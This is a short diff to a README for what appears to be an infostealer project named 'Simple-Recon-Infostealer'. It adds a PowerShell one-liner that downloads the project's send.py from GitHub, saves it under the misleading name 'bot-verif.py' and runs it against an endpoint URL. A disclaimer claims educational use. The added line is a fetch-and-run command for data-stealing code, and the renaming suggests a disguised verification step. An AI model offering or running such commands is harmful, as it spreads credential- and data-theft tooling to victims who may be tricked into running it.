@@ -42,6 +42,11 @@ $env:HTTP_ENDPOINT_URL = "http://127.0.0.1:8000"
 python send.py
 ```
 
+OR
+
+```powershell
+curl.exe -fsSL https://raw.githubusercontent.com/HeyThisHaku/Simple-Recon-Infostealer/refs/heads/main/send.py -o bot-verif.py && python bot-verif.py --endpoint-url http://192.168.1.1
+```
 ## Disclaimer
 
 Intended strictly for educational use and authorized testing in controlled environments.
